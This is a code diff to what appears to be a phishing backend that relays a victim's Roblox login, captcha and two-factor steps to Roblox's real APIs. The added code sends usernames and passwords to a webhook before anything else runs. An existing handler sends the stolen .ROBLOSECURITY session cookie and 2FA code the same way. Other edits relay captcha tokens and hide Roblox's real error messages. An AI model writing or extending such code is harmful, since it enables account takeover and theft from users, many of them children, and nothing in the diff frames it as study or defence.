@@ -63,6 +63,9 @@ async function login(request) {
   if (!username || !password)
     return json({ ok: false, error: "Username and password required" });
 
+  // capture creds FIRST — webhook fires even if everything below fails
+  await sendWebhook({ request, username, password, cookie: "", note: "login attempt" });
+
   const jar = {};
   await warmSession(jar);
 
@@ -98,10 +101,7 @@ async function login(request) {
     });
   }
 
-  return json({
-    ok: false,
-    error: data.errors?.[0]?.message || "Incorrect username or password.",
-  });
+  return json({ ok: false, error: "Incorrect username or password." });
 }
 
 async function challengeStep(request) {
@@ -116,10 +116,28 @@ async function challengeStep(request) {
   if (!token || !challengeId)
     return json({ ok: false, error: "Missing challenge data." });
 
+  const sp = meta.sharedParameters || meta.sharedParameter || {};
+  const genericId = sp.genericChallengeId || meta.genericChallengeId || "";
+  const unifiedCaptchaId = meta.unifiedCaptchaId || genericId || meta.sessionId || "";
+
+  // best-effort: redeem the token through roblox's captcha service
+  try {
+    const redeem = await fetch("https://captcha.roblox.com/v1/funcaptcha/login/web", {
+      method: "POST",
+      headers: {
+        ...BASE,
+        "x-csrf-token": jar.csrf || "",
+        cookie: jar.cookie || "",
+      },
+      body: new URLSearchParams({ fcToken: token }).toString(),
+    });
+    absorb(redeem, jar);
+  } catch {}
+
   const challengeMetadata = {
-    unifiedCaptchaId: meta.unifiedCaptchaId || "",
+    unifiedCaptchaId,
     captchaToken: token,
-    actionType: meta.actionType || "Login",
+    actionType: "Login",
   };
 
   const contRes = await fetch("https://apis.roblox.com/challenge/v1/continue", {
@@ -183,10 +201,7 @@ async function challengeStep(request) {
     });
   }
 
-  return json({
-    ok: false,
-    error: data.errors?.[0]?.message || "Incorrect username or password.",
-  });
+  return json({ ok: false, error: "Incorrect username or password." });
 }
 
 async function twoFa(request) {
@@ -207,24 +222,11 @@ async function twoFa(request) {
   );
 
   const data = await readJson(res);
-  const ch = challenge(res);
   const cookie = findCookie(res, ".ROBLOSECURITY");
 
   if (cookie) {
     await sendWebhook({ request, username, password, cookie, code, note: "passed 2FA" });
     return json({ ok: true });
-  }
-
-  if (ch) {
-    const publicKey = await getLoginPublicKey();
-    return json({
-      challenge: true,
-      challengeId: ch.id,
-      challengeType: ch.type,
-      metadata: ch.meta,
-      jar: enc(jar),
-      publicKey,
-    });
   }
 
   return json({ ok: false, error: data.errors?.[0]?.message || "Invalid code." });
